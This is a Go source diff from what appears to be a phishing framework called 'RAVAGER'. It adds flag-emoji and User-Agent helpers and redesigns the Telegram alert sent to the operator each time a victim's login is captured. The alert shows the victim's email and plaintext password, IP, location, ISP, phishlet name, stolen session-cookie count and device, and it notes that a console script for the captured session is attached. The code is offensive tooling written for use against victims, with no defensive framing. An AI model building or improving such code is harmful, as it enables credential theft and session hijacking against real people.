@@ -27,6 +27,59 @@ func code(s string) string {
 	return "<code>" + html.EscapeString(s) + "</code>"
 }
 
+// flagEmoji turns a two-letter country code into its flag emoji, or "" when
+// the code is not two ASCII letters.
+func flagEmoji(cc string) string {
+	cc = strings.ToUpper(strings.TrimSpace(cc))
+	if len(cc) != 2 || cc[0] < 'A' || cc[0] > 'Z' || cc[1] < 'A' || cc[1] > 'Z' {
+		return ""
+	}
+	return string([]rune{0x1F1E6 + rune(cc[0]-'A'), 0x1F1E6 + rune(cc[1]-'A')})
+}
+
+// uaShort reduces a User-Agent to "Browser · OS" so the alert says what the
+// victim was signing in from without dumping the whole header.
+func uaShort(ua string) string {
+	ua = strings.TrimSpace(ua)
+	if ua == "" {
+		return ""
+	}
+	browser := ""
+	switch {
+	case strings.Contains(ua, "Edg/"):
+		browser = "Edge"
+	case strings.Contains(ua, "OPR/"), strings.Contains(ua, "Opera"):
+		browser = "Opera"
+	case strings.Contains(ua, "Chrome/"):
+		browser = "Chrome"
+	case strings.Contains(ua, "Firefox/"):
+		browser = "Firefox"
+	case strings.Contains(ua, "Safari/"):
+		browser = "Safari"
+	}
+	osName := ""
+	switch {
+	case strings.Contains(ua, "Windows"):
+		osName = "Windows"
+	case strings.Contains(ua, "Android"):
+		osName = "Android"
+	case strings.Contains(ua, "iPhone"), strings.Contains(ua, "iPad"):
+		osName = "iOS"
+	case strings.Contains(ua, "Mac OS X"), strings.Contains(ua, "Macintosh"):
+		osName = "macOS"
+	case strings.Contains(ua, "Linux"):
+		osName = "Linux"
+	}
+	switch {
+	case browser != "" && osName != "":
+		return browser + " · " + osName
+	case browser != "":
+		return browser
+	default:
+		return osName
+	}
+}
+
 // FmtCapture renders a completed capture as a structured Telegram alert.
 // Sections are separated by a rule so the eye can find the credentials first,
 // then the network, then the session.
@@ -40,22 +93,32 @@ func FmtCapture(v *Victim) string {
 	} else if v.Country != "" {
 		loc = v.Country
 	}
+	if flag := flagEmoji(v.CountryCode); flag != "" {
+		loc = flag + " " + loc
+	}
+	when := v.LastSeen.UTC().Format("2006-01-02 15:04:05 UTC")
+	device := uaShort(v.UserAgent)
+
 	var b strings.Builder
-	b.WriteString("<b>🛡️ RAVAGER — CAPTURE</b>\n")
-	b.WriteString("━━━━━━━━━━━━━━━━━━━━━━━━\n")
-	b.WriteString("<b>IDENTITY</b>\n")
-	b.WriteString("👤 <b>User</b>  " + code(v.Username) + "\n")
-	b.WriteString("🔑 <b>Pass</b>  " + code(v.Password) + "\n")
-	b.WriteString("\n<b>NETWORK</b>\n")
-	b.WriteString("🌐 <b>IP</b>  " + code(stripPort(v.IP)) + "\n")
-	b.WriteString("📍 <b>Location</b>  " + esc(loc) + "\n")
-	b.WriteString("🏢 <b>ISP</b>  " + esc(v.ISP) + "\n")
-	b.WriteString("\n<b>SESSION</b>\n")
-	b.WriteString("🎯 <b>Phishlet</b>  " + code(v.Phishlet) + "\n")
-	b.WriteString("🍪 <b>Cookies</b>  " + fmt.Sprintf("%d", len(v.Tokens)) + "\n")
-	b.WriteString("🕒 <b>Captured</b>  " + esc(v.LastSeen.UTC().Format("2006-01-02 15:04:05 UTC")) + "\n")
-	b.WriteString("━━━━━━━━━━━━━━━━━━━━━━━━\n")
-	b.WriteString("📎 Console script attached below.")
+	b.WriteString("<b>🛡️ RAVAGER · CAPTURE</b>\n")
+	b.WriteString("<i>" + esc(v.Phishlet) + "  ·  " + esc(when) + "</i>\n")
+	b.WriteString("━━━━━━━━━━━━━━━━━━━━━━━━━━\n")
+	b.WriteString("👤 <b>IDENTITY</b>\n")
+	b.WriteString("   ├ <b>Email</b>  " + code(v.Username) + "\n")
+	b.WriteString("   └ <b>Password</b>  " + code(v.Password) + "\n")
+	b.WriteString("\n🌐 <b>NETWORK</b>\n")
+	b.WriteString("   ├ <b>IP</b>  " + code(stripPort(v.IP)) + "\n")
+	b.WriteString("   ├ <b>Location</b>  " + esc(loc) + "\n")
+	b.WriteString("   └ <b>ISP</b>  " + esc(v.ISP) + "\n")
+	b.WriteString("\n🍪 <b>SESSION</b>\n")
+	b.WriteString("   ├ <b>Phishlet</b>  " + code(v.Phishlet) + "\n")
+	b.WriteString("   ├ <b>Cookies</b>  " + fmt.Sprintf("%d", len(v.Tokens)) + "\n")
+	if device != "" {
+		b.WriteString("   ├ <b>Device</b>  " + esc(device) + "\n")
+	}
+	b.WriteString("   └ <b>Captured</b>  " + esc(when) + "\n")
+	b.WriteString("━━━━━━━━━━━━━━━━━━━━━━━━━━\n")
+	b.WriteString("📎 <i>Console script attached below.</i>")
 	return b.String()
 }
 
